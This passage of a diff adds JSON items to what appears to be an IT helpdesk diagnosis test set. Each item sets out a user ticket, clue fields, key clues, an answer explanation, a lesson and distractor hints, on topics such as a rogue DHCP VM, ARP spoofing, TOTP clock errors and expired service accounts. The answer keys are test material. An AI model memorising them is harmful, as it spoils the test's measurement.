+   "from": "Network monitoring + Dev floor",
+   "subj": "Random dev PCs lose everything after lunch",
+   "body": "Three people on the dev floor lost internet and Git after lunch; the rest are fine. One of them fixed it by rebooting, then lost it again an hour later.",
+   "c": {
+    "ipcfg": "Affected PC: IPv4 10.99.0.112/24, gateway 10.99.0.1, DNS 10.99.0.1, DHCP Server 10.99.0.1, lease obtained 13:12.\nWorking PC: 10.40.6.88/22, gateway 10.40.4.1, DHCP Server 10.40.0.10.",
+    "svc": "DHCP01 scope 10.40.4.0/22: 61% used, healthy. Switch MAC table: 10.99.0.1 = 00:15:5d:0a:41:07 (Hyper-V virtual NIC range) learned on Gi2/0/31, Karl's desk.",
+    "ping": "Affected PC: 10.99.0.1 replies. 10.40.0.10 and anything on the internet: Request timed out.",
+    "remote": "Karl: \"I'm testing a firewall VM for my home lab. Its LAN side is on the external virtual switch so I could reach it from my laptop.\""
+   },
+   "key": [
+    "ipcfg",
+    "svc"
+   ],
+   "why": "A test firewall VM on Karl's workstation is bridged onto the office LAN with its own DHCP server running. PCs that renew sometimes take its offer and land on a fake 10.99.0.0/24 network with no way out. Move the VM to an internal virtual switch (or turn its DHCP off) and enable DHCP snooping on the access switches.",
+   "lesson": "Read 'DHCP Server' in ipconfig /all. If it isn't your DHCP server, find its MAC on the switch; 00:15:5D (Hyper-V) and other virtual MACs point to a VM on someone's desk.",
+   "topics": [
+    "Networking",
+    "DHCP"
+   ],
+   "near": {
+    "dhcp_exhausted": "The real scope is only 61% used and the PCs do have leases, just from the wrong server."
+   }
+  },
+  {
+   "id": "hd-0087",
+   "dx": "recipient_typo",
+   "from": "Oliver, Facilities",
+   "subj": "Emails to Sarah in HR come straight back",
+   "body": "Every email I send to Sarah Clarke (she's Sarah Doyle now) comes straight back to me. Other people can email her. I just type her name and pick her from the list like I always have.",
+   "c": {
+    "error": "Undeliverable: Your message to Sarah Clarke couldn't be delivered. Remote server returned '550 5.1.1 RESOLVER.ADR.ExRecipNotFound; not found'.",
+    "ad": "Sarah Doyle's account and mailbox were created new on 20/11/2026 (the HR system creates a new identity on a name change). The old sarah.clarke object was deleted; its old addresses were not added to the new mailbox.",
+    "remote": "In Outlook, typing 'Sar' suggests 'Sarah Clarke' from the autocomplete list, which points at the deleted mailbox's old internal address. Choosing 'Sarah Doyle' from the Global Address List delivers fine.",
+    "others": "Colleagues who picked her from the address book since the change have no problems.",
+    "svc": "Exchange Online service health: no incidents."
+   },
+   "key": [
+    "remote",
+    "ad"
+   ],
+   "why": "Outlook's autocomplete cache still holds the address of Sarah's old, deleted mailbox, so every message he sends that way goes to someone who no longer exists. Remove the autocomplete entry and pick her from the address book; adding the old addresses (SMTP and X500) to her new mailbox stops it for everyone else.",
+   "lesson": "Bounces from one sender only, to a person who clearly exists, point at that sender's autocomplete (nickname) cache. After an account is recreated, keep the old SMTP and X500 addresses as proxies.",
+   "topics": [
+    "Outlook",
+    "Exchange"
+   ],
+   "near": {
+    "mailbox_full": "The bounce says 'not found', not 'full'. Which address is Outlook really sending to?"
+   }
+  },
+  {
+   "id": "hd-0088",
+   "dx": "license",
+   "from": "Hannah, HR",
+   "subj": "Three new hires can't get into Outlook or Teams",
+   "body": "We onboarded Lisa, Omar and Ben today. They can log on to Windows, but Outlook says it can't open their email folders and Teams won't let them in. Last month's starters were fine.",
+   "c": {
+    "ad": "Entra ID → Users → Lisa Park → Licenses: (none). Groups: All Staff, Lic-M365-E3-Staff. Omar and Ben look the same.",
+    "svc": "Entra ID → Groups → Lic-M365-E3-Staff → Licenses: 'Some users have licensing errors (3)'. Error for each: Not enough licenses (CountViolation).",
+    "chg": "M365 admin center → Billing → Your products: Microsoft 365 E3: 250 purchased, 250 assigned, 0 available. Subscription active, renews 01/03/2027.",
+    "error": "Outlook: 'Cannot open your default email folders.' Exchange Online: Get-Mailbox lisa.park → The operation couldn't be performed because object 'lisa.park' couldn't be found.",
+    "others": "The two hires from last week work fine; they were added before the last seats went."
+   },
+   "key": [
+    "svc",
+    "chg"
+   ],
+   "why": "Group-based licensing tried to give the new hires an E3 licence, but every purchased seat is already assigned, so the assignment failed with CountViolation. Without a licence Exchange Online never creates a mailbox and Teams refuses them. Buy seats or reclaim them from leavers, then reprocess the group.",
+   "lesson": "With group-based licensing, 'user is in the group' doesn't mean 'user has a licence'. Check the group for licensing errors; 'Not enough licenses' means you're out of seats.",
+   "topics": [
+    "Microsoft 365",
+    "Entra ID",
+    "Licensing"
+   ],
+   "near": {
+    "subscription_lapsed": "The subscription is active and renews in March. Count the free seats."
+   }
+  },
+  {
+   "id": "hd-0089",
+   "dx": "gpu_failing",
+   "from": "Tom, 3D Visualisation",
+   "subj": "Coloured squares all over my screen when I render",
+   "body": "When I start a render the screen fills with little green and pink squares, then goes black and I have to hold the power button. Today it happened on the boot screen before Windows had even started!",
+   "c": {
+    "remote": "You power-cycle WS-VIS02 and open UEFI setup: green and magenta checkerboard speckles are visible on the setup screen too, before any OS or driver has loaded.",
+    "change": "\"IT did a clean reinstall of the graphics software on Monday. Didn't help at all.\"",
+    "logs": "System log: Display Event 4101 'Display driver nvlddmkm stopped responding and has successfully recovered' x9 this week. Kernel-Power Event 41 after each forced power-off.",
+    "res": "HWiNFO during a 2-minute test render: GPU temperature 97 °C and rising, GPU fan 0 RPM. CPU 62 °C, RAM 31% used, disk 44% used.",
+    "chg": "WS-VIS02 bought in 2021. No hardware changes logged."
+   },
+   "key": [
+    "remote",
+    "res"
+   ],
+   "why": "Artefacts on the UEFI setup screen are drawn before Windows or any driver is loaded, so the graphics card itself is producing them. Its fan has stopped, the GPU heats to 97 °C under load and then crashes. The clean driver reinstall already ruled the software out: replace the card (or at least its cooler).",
+   "lesson": "Artefacts that also appear in BIOS/UEFI or POST screens rule out the driver: it's hardware. Check GPU temperature and fan speed under load.",
+   "topics": [
+    "Hardware",
+    "Troubleshooting"
+   ],
+   "near": {
+    "driver": "A clean driver reinstall didn't help, and the squares appear before Windows loads. Can a driver draw on the UEFI screen?"
+   }
+  },
+  {
+   "id": "hd-0090",
+   "dx": "mitm",
+   "from": "Lucy, Finance",
+   "subj": "Every website says my connection isn't private",
+   "body": "Chrome and Edge both show the red 'Your connection is not private' page on every site, even the bank. Two people near me get it too. Should I click Advanced and continue?",
+   "c": {
+    "error": "Certificate presented for www.example.com: Issued by 'mitmproxy', Organization 'mitmproxy'. Valid from yesterday. The same issuer appears on every HTTPS site.",
+    "remote": "arp -a on Lucy's PC:\n  10.10.4.1    3c-52-82-1a-90-ef   dynamic\n  10.10.4.77   3c-52-82-1a-90-ef   dynamic\nThe core switch (the real gateway for every VLAN) has MAC 70-6d-15-02-44-01.",
+    "svc": "Switch MAC table: 3c-52-82-1a-90-ef on port Gi2/0/14 → desk 4.22, PC-4-22 (10.10.4.77), issued to a temporary contractor last week.",
+    "chg": "No proxy changes. TLS inspection is not deployed in this company.",
+    "clock": "Lucy's PC clock is correct (rules out certificate date errors)."
+   },
+   "key": [
+    "remote",
+    "error"
+   ],
+   "why": "PC-4-22 is answering ARP for the gateway's IP (ARP spoofing), so nearby PCs send their traffic to it, and it decrypts HTTPS with its own mitmproxy certificate before forwarding it. Nobody should click through. Shut the switch port, preserve the PC for investigation, and reset any passwords typed on the affected PCs.",
+   "lesson": "Certificate warnings on every site with the same unknown issuer means interception. In arp -a, the gateway's IP sharing a MAC with another LAN host is ARP spoofing. Never click through: isolate and escalate.",
+   "topics": [
+    "Security",
+    "TLS",
+    "ARP"
+   ],
+   "near": {
+    "cert_expired": "These certificates aren't expired: every site is signed by the same unknown issuer.",
+    "proxy": "No proxy is configured. Who is answering as the gateway?"
+   }
+  },
+  {
+   "id": "hd-0091",
+   "dx": "ip_conflict",
+   "from": "Ahmed, Accounts",
+   "subj": "S: drive comes and goes for half the office",
+   "body": "Some of us lose the S: drive for a few minutes, then it comes back. When mine works Kate's doesn't, and the other way round. It started this afternoon.",
+   "c": {
+    "ping": "ping files01 (10.10.1.20) from Ahmed's PC: replies with TTL=64. From Kate's PC: replies with TTL=128.",
+    "remote": "arp -a on Ahmed's PC: 10.10.1.20  00-1b-a9-4c-22-10  dynamic\narp -a on Kate's PC:  10.10.1.20  00-15-5d-0a-01-20  dynamic",
+    "svc": "Switch MAC table: 00-1b-a9-4c-22-10 on Gi1/0/31, patched to the new label printer in the post room. 00-15-5d-0a-01-20 is FILES01 (Hyper-V VM) on the host uplink.",
+    "chg": "CHG-3175 (today 13:30): post room label printer installed by the vendor. Static IP set on the device: 10.10.1.20, 'free address from the old spreadsheet'.",
+    "logs": "FILES01 System log, Tcpip Event 4199: The system detected an address conflict for IP address 10.10.1.20 with the system having network hardware address 00-1B-A9-4C-22-10. Network operations on this system may be disrupted as a result.",
+    "dns": "files01.corp.example → 10.10.1.20 (correct record)."
+   },
+   "key": [
+    "remote",
+    "logs"
+   ],
+   "why": "The vendor gave the new label printer the file server's IP address. Each PC's ARP cache ends up with whichever device answered last, so some users reach FILES01 and others reach the printer, and it flips. The different TTLs (64 for the printer, 128 for Windows) give it away too. Re-address the printer and update the IP spreadsheet (or use DHCP reservations).",
+   "lesson": "Intermittent reachability that flips between clients means two devices are answering for one IP. Compare arp -a MAC addresses across clients; Event 4199 names the other MAC, and the switch MAC table finds its port.",
+   "topics": [
+    "Networking",
+    "ARP"
+   ],
+   "near": {
+    "dns_record": "DNS points at the right IP. The question is which device answers on that IP."
+   }
+  },
+  {
+   "id": "hd-0092",
+   "dx": "pending_reboot",
+   "from": "Grace, Legal",
+   "subj": "Company Portal says my laptop isn't compliant",
+   "body": "I can't open Outlook on the web any more, it says my device must be compliant. Company Portal mumbles something about the OS version. I turn the laptop off every evening, so it's always fresh!",
+   "c": {
+    "error": "Company Portal → Check status: 'Minimum OS version required: 10.0.22631.4460. This device: 10.0.22631.4317.'",
+    "res": "systeminfo | find \"Boot Time\"\nSystem Boot Time:          09/11/2026, 08:12:44\nTask Manager → Performance → CPU: Up time 27:01:33:10",
+    "logs": "WindowsUpdateClient Event 19 (12/11/2026): Installation Successful: Windows successfully installed the following update: 2026-11 Cumulative Update for Windows 11 Version 23H2.\nSettings → Windows Update: 'Restart required'.",
+    "remote": "Control Panel → Power Options → Choose what the power buttons do: 'Turn on fast startup (recommended)' is ticked.",
+    "ad": "Entra ID account fine, MFA registered. Intune device record: compliance policy 'Win-Baseline' → Minimum OS version: Not compliant. All other settings compliant."
+   },
+   "key": [
+    "res",
+    "logs"
+   ],
+   "accept": [
+    "hdd_fast_startup"
+   ],
+   "why": "The November cumulative update installed but never finished, because the laptop hasn't really restarted in 27 days: with Fast Startup, Shut down hibernates the kernel instead of booting fresh. Until a real Restart completes the update, the OS build stays below the compliance minimum and Conditional Access blocks her.",
+   "lesson": "Days of uptime on a PC that is 'switched off every night' means Fast Startup. Updates only complete on a real Restart, so check uptime and pending restarts before chasing compliance or app faults.",
+   "topics": [
+    "Windows Update",
+    "Intune",
+    "Compliance"
+   ],
+   "near": {
+    "conditional_access": "Conditional Access is doing its job. Why does the device fail the OS version check?"
+   }
+  },
+  {
+   "id": "hd-0093",
+   "dx": "totp_clock",
+   "from": "Isabel, Finance (just back from a trip)",
+   "subj": "Payment portal numbers wrong since I got back from Lisbon",
+   "body": "Since I flew back from Lisbon the six-digit numbers from my app don't work for the payment portal. The time on my phone is right, I fixed it myself when I landed!",
+   "c": {
+    "clock": "Phone: automatic time zone OFF, zone set by hand to Lisbon (UTC+0). Time adjusted by hand to show 14:05. Real local time here is 14:05 CET (UTC+1), so the phone thinks UTC is 14:05 when it is really 13:05.",
+    "remote": "You watch her: the app shows a number, she types it with 20 seconds to spare, the portal says 'Invalid code'. A push approval for her Microsoft 365 sign-in, in the same app, works fine.",
+    "ad": "Payment portal token registered on this phone in March. No recent re-enrolment, account not locked.",
+    "change": "\"Automatic time kept getting it wrong abroad, so I switched it off and set it myself.\""
+   },
+   "key": [
+    "clock"
+   ],
+   "why": "TOTP codes are based on UTC, not on the time shown on screen. With the zone left on Lisbon and the clock moved by hand to look right locally, the phone's idea of UTC is an hour ahead, so every code is an hour early. Push approvals don't depend on the clock, which is why they still work. Turn automatic date, time and time zone back on.",
+   "lesson": "TOTP depends on UTC. A phone with the wrong time zone but a hand-corrected clock looks right yet is an hour out; always set date, time and zone automatically.",
+   "topics": [
+    "MFA",
+    "Time"
+   ],
+   "near": {
+    "mfa_old_phone": "The token is on the right phone and push approvals work. Look at how the phone works out the time."
+   }
+  },
+  {
+   "id": "hd-0094",
+   "dx": "split_tunnel",
+   "from": "Kim, Data Analyst (remote)",
+   "subj": "New BI server times out from home",
+   "body": "The new BI server (bi02) times out from home on the VPN. The old one, bi01, and everything else I use work fine. Colleagues in the office say bi02 is fast for them.",
+   "c": {
+    "dns": "bi02.corp.example → 10.60.2.15 (answered by VPN DNS 10.10.0.10). bi01.corp.example → 10.20.3.40.",
+    "remote": "tracert -d bi02:  1  192.168.0.1   2  *  *  *   3  *  *  *  Request timed out.\ntracert -d bi01:  1  10.255.0.1   2  10.20.3.40",
+    "ipcfg": "route print (VPN connected): 10.10.0.0/16, 10.20.0.0/16 and 10.30.0.0/16 via the VPN adapter (10.255.0.1). No route for 10.60.0.0/16. Default route 0.0.0.0/0 via 192.168.0.1 (home router).",
+    "chg": "CHG-3098 (3 weeks ago): new datacentre subnet 10.60.0.0/16 brought live, BI02 deployed there. VPN profile not in scope of the change.",
+    "ping": "Home network is 192.168.0.0/24; no overlap with any corporate range."
+   },
+   "key": [
+    "ipcfg",
+    "remote"
+   ],
+   "why": "The VPN uses split tunnelling and its list of corporate networks was never updated for the new 10.60.0.0/16 subnet. Traffic to bi02 follows the default route to the home router and dies on the internet. Add the subnet to the VPN profile's included routes.",
+   "lesson": "With split tunnelling, every new corporate subnet has to be added to the VPN's route list. If tracert's first hop is the home router, the VPN isn't carrying that destination.",
+   "topics": [
+    "VPN",
+    "Routing"
+   ],
+   "near": {
+    "subnet_overlap": "The home network is 192.168.0.0/24, no overlap. Look at which networks the VPN actually carries.",
+    "firewall_rule": "The traffic never enters the VPN at all: the first hop is the home router."
+   }
+  },
+  {
+   "id": "hd-0095",
+   "dx": "computer_disabled",
+   "from": "Daniel, Field Sales",
+   "subj": "Laptop won't let me log in after my sabbatical",
+   "body": "First day back after four months off. The login screen says the trust relationship between this workstation and the primary domain failed. My password works fine on webmail.",
+   "c": {
+    "ad": "Get-ADComputer LT-SAL-0187 -Properties Enabled,LastLogonDate,Description\nEnabled       : False\nLastLogonDate : 03/08/2026 17:41:02\nDescription   : Inactive > 90 days - disabled by StaleComputers.ps1 2026-11-04",
+    "logs": "DC01 Security log, Event 4768 (Kerberos TGT request): Account Name: LT-SAL-0187$  Result Code: 0x12 (client's credentials have been revoked).",
+    "chg": "Standard change STD-114 (monthly): StaleComputers.ps1 disables computer objects with no logon for 90 days and deletes them after 180.",
+    "ping": "Laptop on the office LAN: DC01 and DC02 reply. nltest /dsgetdc:corp.example returns DC01.",
+    "clock": "Laptop clock matches DC01 to within a second."
+   },
+   "key": [
+    "ad",
+    "logs"
+   ],
+   "why": "The monthly cleanup script disabled the laptop's computer object while he was away. The laptop finds a DC without trouble, but the DC refuses the machine's own account (Kerberos 0x12, credentials revoked), so domain logon fails with the trust message. Re-enable the object; no rejoin is needed because the machine password was never changed while it was offline.",
+   "lesson": "'Trust relationship failed' doesn't always mean a broken machine password. Check whether the computer object is disabled first; stale-object cleanups are a common cause and re-enabling fixes it without a rejoin.",
+   "topics": [
+    "Active Directory",
+    "Kerberos"
+   ],
+   "near": {
+    "trust_broken": "Close, but the machine password still matches. Look at the state of the computer object itself.",
+    "dc_unreachable": "nltest finds DC01 and the DCs reply. The DC is reachable; it's refusing something."
+   }
+  },
+  {
+   "id": "hd-0096",
+   "dx": "dhcp_exhausted",
+   "from": "Reception, Ground floor",
+   "subj": "New desk phones stuck on 'Configuring IP'",
+   "body": "We put out 20 new desk phones for the sales team yesterday. About half of them sit on 'Configuring IP...' forever. The older phones next to them work fine.",
+   "c": {
+    "svc": "DHCP01 → scope 10.30.8.0/26 'Voice-GF': address range 10.30.8.2-10.30.8.62 (61 addresses), 61 in use, 0 available (100%). Lease duration 8 days.",
+    "ipcfg": "Phone network status page: VLAN 30 (learned via LLDP-MED), DHCP: timeout, IP address: none.",
+    "logs": "DHCP01 System log, DHCP-Server Event 1063: There are no IP addresses available for lease in the scope or superscope \"10.30.8.0\".",
+    "chg": "CHG-3120: 20 extra handsets for Sales (ground floor). Network impact assessed as 'none'.",
+    "ping": "Working phones on VLAN 30 reach the call manager fine."
+   },
+   "key": [
+    "svc",
+    "logs"
+   ],
+   "why": "The voice scope is a /26 with 61 usable addresses and they are all leased, so the new phones get no offer. They are on the right VLAN (LLDP-MED works); there is simply nothing left to hand out. Widen the scope (for example a /25) and keep an eye on utilisation.",
+   "lesson": "Adding devices also means checking DHCP scope capacity. 'Configuring IP' or a DHCP timeout on a correctly tagged device plus a 100% scope is exhaustion; Event 1063 confirms it.",
+   "topics": [
+    "DHCP",
+    "VoIP"
+   ],
+   "near": {
+    "wrong_vlan": "The phones learn VLAN 30 correctly. They just can't get an address in it."
+   }
+  },
+  {
+   "id": "hd-0097",
+   "dx": "driver",
+   "from": "Priya, Marketing",
+   "subj": "Both desk monitors go black every few minutes",
+   "body": "Since Wednesday my two monitors on the dock blink off for a couple of seconds and then come back. The laptop screen does it too sometimes. Very distracting in calls.",
+   "c": {
+    "change": "\"I didn't install anything. It did some updates on Tuesday night, I think.\"",
+    "logs": "System log, 14 entries since Wednesday 08:50:\nSource: Display  Event ID: 4101\nDisplay driver igfx stopped responding and has successfully recovered.",
+    "chg": "Intune, Tuesday 22:00: Windows Update for Business driver policy approved 'Intel - Display - 31.0.101.5590' for the Latitude fleet (previous version 31.0.101.4502).",
+    "others": "Three other people on the 4th floor with the same laptop model report the same blinking, all since Wednesday.",
+    "remote": "Swapped the DisplayPort cable and tried a spare dock: it still blanks. Device Manager → Display adapters → Intel(R) Iris(R) Xe Graphics: Driver Date 11/05/2026, 'Roll Back Driver' is available."
+   },
+   "key": [
+    "logs",
+    "chg"
+   ],
+   "why": "A display driver approved for the whole laptop model on Tuesday night keeps hanging. Windows' timeout detection and recovery (TDR) resets it each time (Event 4101), which blanks every connected screen for a moment. Same model, same day, new cable and dock make no difference: roll back the driver and pull that version from the update policy.",
+   "lesson": "Event 4101 'display driver stopped responding and has recovered' that starts right after a driver push, on one hardware model, points at the driver: roll back, then block that version fleet-wide.",
+   "topics": [
+    "Windows",
+    "Drivers",
+    "Intune"
+   ],
+   "near": {
+    "display_cable": "A new cable and a different dock changed nothing, and the laptop's own panel blinks too. What changed on Tuesday?"
+   }
+  },
+  {
+   "id": "hd-0098",
+   "dx": "wifi_guest",
+   "from": "Fatima, Procurement",
+   "subj": "Internet fine, but H: and P: have red crosses",
+   "body": "Since I changed my password this morning my laptop has internet and Teams, but the H: and P: drives have red crosses and the purchasing system says server not found. I'm at my normal desk.",
+   "c": {
+    "ipcfg": "Wireless LAN adapter Wi-Fi: SSID CORP-GUEST. IPv4 172.20.40.117/22, gateway 172.20.40.1, DNS 172.20.40.1. Connection-specific DNS suffix: (blank).",
+    "logs": "WLAN-AutoConfig Event 8002 (08:47): WLAN AutoConfig service failed to connect to a wireless network. Network SSID: CORP-SECURE. Failure Reason: Explicit Eap failure received.\nEvent 8001 (08:48): WLAN AutoConfig service has successfully connected to a wireless network. Network SSID: CORP-GUEST.",
+    "change": "\"I changed my password on my phone first. Then the laptop asked me something about the wireless and I just cancelled it.\"",
+    "dns": "nslookup files01 → *** 172.20.40.1 can't find files01: Non-existent domain",
+    "ad": "Account fine: password changed 08:40 today, not locked out."
+   },
+   "key": [
+    "ipcfg",
+    "logs"
+   ],
+   "why": "After the password change, 802.1X authentication on CORP-SECURE failed and she cancelled the credential prompt, so Windows quietly joined the remembered CORP-GUEST network. Guest gets internet only, so cloud apps work while file shares and the purchasing system don't exist from there. Reconnect to CORP-SECURE with the new password and remove the guest profile.",
+   "lesson": "Internet works but nothing internal does: check the SSID and IP range first. Laptops silently fall back to a remembered guest network when corporate Wi-Fi authentication fails.",
+   "topics": [
+    "Wireless",
+    "802.1X"
+   ],
+   "near": {
+    "dns_record": "Those DNS answers come from the guest network's resolver. Which network is she on?",
+    "stale_creds": "The old Wi-Fi credentials explain why it switched, but which network is the laptop on now?"
+   }
+  },
+  {
+   "id": "hd-0099",
+   "dx": "cron_tz",
+   "from": "Ravi, Payments dev team",
+   "subj": "Settlement export now lands at 1am, bank is unhappy",
+   "body": "We moved the settlement export off the old VM onto Kubernetes on Monday. Same '0 6 * * *' line as before, but the bank says the file now arrives at 01:00 our time, before the day's batch closes.",
+   "c": {
+    "chg": "CHG-3121: settlement-export moved from VM PAY-BATCH01 (TZ America/New_York) to a CronJob in namespace payments.",
+    "logs": "kubectl get cronjob settlement-export -n payments -o yaml | grep -iE 'schedule|timezone'\n  schedule: 0 6 * * *\nkubectl get jobs -n payments\n  settlement-export-29939400   Complete   1/1   41s   (started 2026-12-04T06:00:03Z)",
+    "clock": "Cluster nodes are NTP-synced and run in UTC. The office is in New York (UTC−5 in winter).",
+    "svc": "Export finishes in 41 s; file content verified correct by the bank."
+   },
+   "key": [
+    "logs",
+    "clock"
+   ],
+   "why": "A CronJob without spec.timeZone is interpreted in the controller's time zone, which is UTC here. '0 6 * * *' therefore fires at 06:00 UTC, which is 01:00 in New York. Set spec.timeZone: America/New_York on the CronJob.",
+   "lesson": "A schedule line means nothing without its time zone. Containers and Kubernetes default to UTC: set the zone explicitly (spec.timeZone, CRON_TZ or TZ) whenever you move a scheduled job.",
+   "topics": [
+    "Kubernetes",
+    "Scheduling"
+   ],
+   "near": {
+    "clock_skew": "The clocks are exactly right. They're just reading a different zone."
+   }
+  },
+  {
+   "id": "hd-0100",
+   "dx": "totp_clock",
+   "from": "Jake, Customer Service",
+   "subj": "The 6-digit numbers for VPN never work",
+   "body": "The VPN asks for the six-digit number from my authenticator app and says invalid every single time. I type it really carefully before it runs out. It worked last month.",
+   "c": {
+    "ad": "OTP server: soft token for jake.ito enrolled 02/05/2026 by QR on his current phone. Account not locked, AD password valid.",
+    "clock": "Phone → Settings → Date & time: 'Set automatically' OFF. Phone shows Sun 7 Dec 14:21. Your PC and the OTP server (NTP-synced): Sat 6 Dec 14:21.",
+    "change": "\"Hmm, my son was playing a farming game on it at the weekend and said he 'skipped ahead a day' so his crops would grow...\"",
+    "logs": "OTP server: jake.ito OTP verification failed - no match within the allowed window (±1 step). 11 failures today.",
+    "others": "Nobody else has VPN sign-in problems."
+   },
+   "key": [
+    "clock",
+    "change"
+   ],
+   "why": "TOTP codes are calculated from the current time. His son moved the phone's date a day ahead to cheat a game, so the app is generating tomorrow's codes and none falls inside the server's window. Turning automatic date and time back on fixes it straight away.",
+   "lesson": "If one person's TOTP codes always fail, compare their device's date, time and time zone with real time before re-enrolling or resetting anything.",
+   "topics": [
+    "MFA",
+    "Time"
+   ],
+   "near": {
+    "mfa_old_phone": "The token is on his current phone. Look at what the phone thinks the date is."
+   }
+  },
+  {
+   "id": "hd-0101",
+   "dx": "runaway_log",
+   "from": "ERP Support",
+   "subj": "ERP throws a red error on every invoice post",
+   "body": "Since about 10:40 every time anyone posts an invoice in the ERP we get a red error box that mentions the database. Looking things up still works. It's month end!!",
+   "c": {
+    "error": "Msg 9002, Level 17: The transaction log for database 'ERP_PROD' is full due to 'LOG_BACKUP'.",
+    "res": "SQL01: L: (log volume) 0 bytes free of 400 GB. ERP_PROD_log.ldf = 399.6 GB. D: (data volume) 61% used.",
+    "svc": "SELECT name, recovery_model_desc, log_reuse_wait_desc FROM sys.databases WHERE name='ERP_PROD';\nERP_PROD | FULL | LOG_BACKUP\nmsdb backup history: last full backup last night; last log backup 08/11/2026.",
+    "chg": "CHG-3010 (09/11/2026): backups migrated to a new backup product. Nightly full backups configured; transaction log backups not set up.",
+    "remote": "sp_who2: no sessions blocked (BlkBy empty for all)."
+   },
+   "key": [
+    "error",
+    "svc"
+   ],
+   "why": "ERP_PROD uses the FULL recovery model, which keeps every change in the transaction log until a log backup is taken. Since the backup migration no log backups have run, so the .ldf grew until it filled the volume, and every write now fails with error 9002. Take a log backup, restore the log backup schedule, then shrink the file once.",
+   "lesson": "FULL recovery without regular log backups means an ever-growing .ldf. log_reuse_wait_desc tells you what is stopping the log from being reused.",
+   "topics": [
+    "SQL Server",
+    "Backups"
+   ],
+   "near": {
+    "db_blocking": "No sessions are blocked. What does SQL Server say the log is waiting for?",
+    "disk_full": "The volume is full, but what filled it?"
+   }
+  },
+  {
+   "id": "hd-0102",
+   "dx": "driver",
+   "from": "Noah, Sales",
+   "subj": "Camera is just a black box in every call",
+   "body": "My laptop camera worked on Friday. Today Teams shows a black box and the Camera app says it can't find a camera. The little privacy shutter is open, I checked twice.",
+   "c": {
+    "error": "Camera app: We can't find your camera. Check to be sure it's connected and installed properly, that it isn't being blocked by antivirus software, and that your camera drivers are up-to-date. 0xA00F4244 <NoCamerasAreAttached>",
+    "remote": "Device Manager → Cameras → Integrated Camera (yellow triangle): 'This device cannot start. (Code 10)'. Driver tab: Driver Date 27/11/2026; 'Roll Back Driver' available. Privacy & security → Camera: access on, Teams allowed.",
+    "logs": "WindowsUpdateClient Event 19 (Mon 01:12): Installation Successful: Windows successfully installed the following update: Vendor - Camera - 10.0.22621.20078.",
+    "change": "\"Nothing, apart from it doing updates overnight on Sunday.\"",
+    "others": "Two colleagues with the same laptop model have had black cameras since Monday too."
+   },
+   "key": [
+    "remote",
+    "logs"
+   ],
+   "why": "An overnight camera driver update left the device unable to start (Code 10). The privacy settings and shutter are fine, and the same model fails across the team. Roll back the driver and hide or pause that driver update.",
+   "lesson": "A device that stops right after a driver update and shows an error code in Device Manager: roll the driver back first, and check whether the same model is affected elsewhere.",
+   "topics": [
+    "Windows",
+    "Drivers"
+   ],
+   "near": {
+    "hdd_update_stuck": "The update installed fine. It's what it installed that's the problem."
+   }
+  },
+  {
+   "id": "hd-0103",
+   "dx": "mailbox_full",
+   "from": "Megan, Support Team Lead",
+   "subj": "Support inbox has gone very quiet",
+   "body": "Our support@ address normally gets 200+ messages a day. Since Thursday afternoon almost nothing, and two customers phoned to say their emails came back with an error.",
+   "c": {
+    "error": "Customer's bounce message: Remote server returned '554 5.2.2 mailbox full; STOREDRV.Deliver.Exception:QuotaExceededException.MapiExceptionShutoffQuotaExceeded'",
+    "svc": "Get-MailboxStatistics support | fl TotalItemSize,ItemCount\nTotalItemSize : 49.99 GB (53,676,329,779 bytes)\nItemCount     : 412,887\nGet-Mailbox support | fl ProhibitSendReceiveQuota\nProhibitSendReceiveQuota : 50 GB (53,687,091,200 bytes)",
+    "chg": "No changes to mail flow rules or connectors. support@ is a shared mailbox with no licence and no archive.",
+    "others": "sales@ and accounts@ (also shared mailboxes) receive normally."
+   },
+   "key": [
+    "error",
+    "svc"
+   ],
+   "why": "The unlicensed shared mailbox reached its 50 GB limit, so Exchange rejects every new message with 5.2.2 and the sender gets a bounce. Clean out or export old mail, or licence the mailbox and enable an archive with a retention policy.",
+   "lesson": "A 5.2.2 bounce means the recipient is over quota, not that the address is wrong. Unlicensed shared mailboxes stop at 50 GB and can't have an archive without a licence.",
+   "topics": [
+    "Exchange Online",
+    "Email"
+   ],
+   "near": {
+    "mail_rule": "Mail isn't vanishing silently: senders get a bounce. Read its status code."
+   }
+  },
+  {
+   "id": "hd-0104",
+   "dx": "pw_expired",
+   "from": "Backup report (automated)",
+   "subj": "Backup summary: 0 of 14 succeeded",
+   "body": "Nightly backup summary for 05/12/2026: 14 failed, 0 succeeded. Error on all: 'Unable to connect to the backup agent service'. Previous night: 14 succeeded.",
+   "c": {
+    "svc": "BKP01: service 'Backup Agent Service' is Stopped. Log On As: CORP\\svc-backup. Manual start → Error 1069: The service did not start due to a logon failure.",
+    "logs": "BKP01 System log, Event 7000: The Backup Agent Service service failed to start due to the following error: The service did not start due to a logon failure.\nBKP01 Security log, Event 4625: Logon Type 5, Account Name svc-backup, Status 0xC000006E, Sub Status 0xC0000071.",
+    "ad": "Get-ADUser svc-backup -Properties PasswordLastSet,PasswordNeverExpires,PasswordExpired\nPasswordLastSet      : 05/09/2026 02:10:51\nPasswordNeverExpires : False\nPasswordExpired      : True",
+    "res": "BKP01 C: 38% used; backup target NAS 52% free.",
+    "chg": "No changes logged against BKP01 or the backup software."
+   },
+   "key": [
+    "logs",
+    "ad"
+   ],
+   "why": "The backup service runs as a normal domain account that follows the 90-day password policy. Its password expired, so the service can't log on (Error 1069, sub status 0xC0000071) and every backup fails. Set a new password and update the service; better, move it to a group managed service account.",
+   "lesson": "Event 7000 or Error 1069 'logon failure' on a service: check the service account's password status first. Service accounts should be gMSAs or have managed rotation, not the user expiry policy.",
+   "topics": [
+    "Active Directory",
+    "Service accounts"
+   ],
+   "near": {
+    "service_crashed": "The service didn't crash: it can't log on. Why not?"
+   }
+  },
+  {
+   "id": "hd-0105",
+   "dx": "printer_ip",
+   "from": "Service desk (several calls)",
+   "subj": "Five printers offline since the weekend",
+   "body": "Since Monday morning we've had calls from five different floors: printer shows offline and jobs pile up. The printers themselves look fine and print a config page OK. All the other printers work.",
+   "c": {
+    "chg": "CHG-3140 (Saturday): DHCP moved from DHCP01 to DHCP03. Scopes recreated by hand on DHCP03; 'copy the reservations over later' noted as a follow-up.",
+    "svc": "DHCP03 scope 10.40.0.0/22: 0 reservations. Lease for PRN-F2-01 (MAC 00-80-77-31-0a-5c): 10.40.1.143. On DHCP01 it had a reservation for 10.40.0.21.",
+    "ping": "From PRINT01: 10.40.0.21 (port of queue PRN-F2-01): Request timed out. 10.40.1.143: Reply from 10.40.1.143, TTL=64.",
